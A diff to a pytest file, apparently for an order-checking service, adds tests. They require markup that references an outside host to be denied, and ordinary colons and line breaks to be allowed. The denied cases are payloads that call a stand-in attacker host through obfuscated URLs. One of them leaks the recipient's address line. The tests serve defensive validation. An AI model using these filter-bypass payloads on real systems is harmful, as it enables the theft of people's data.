@@ -486,3 +486,39 @@ def test_check_request_namespace_from_a_merge_variable_is_allowed(order, config)
     order["mergeVariables"] = {"art": SVG}
     decision = run(order, config)
     assert decision.allowed, decision.reason_code
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        '<img src="https:evil.example/?a={{to.addressLine1}}">',
+        '<img src="HTTP:evil.example/a.png">',
+        '<img src="ftp:evil.example/a.png">',
+        '<img src="wss:evil.example/a">',
+        '<img src="/\t/evil.example/a.png">',
+        '<img src="/\n/evil.example/a.png">',
+        '<img src="/\r\n/evil.example/a.png">',
+        '<img src="/&#9;/evil.example/a.png">',
+        '<img src="h&#9;ttps:evil.example/a.png">',
+        SVG + '<image href="https:evil.example/a.png"/>',
+    ],
+)
+def test_check_request_remote_reference_without_slashes_is_denied(
+    order, config, markup
+):
+    order["frontHTML"] = markup
+    assert deny_code(order, config) == "remote_reference"
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        "<p>Merry Christmas: see you soon</p>",
+        '<img src="data:image/png;base64,iVBORw0KGgo=">',
+        "<p>Line one\nline two\tand a tab</p>",
+    ],
+)
+def test_check_request_colons_and_line_breaks_alone_are_allowed(order, config, markup):
+    order["frontHTML"] = markup
+    decision = run(order, config)
+    assert decision.allowed, decision.reason_code
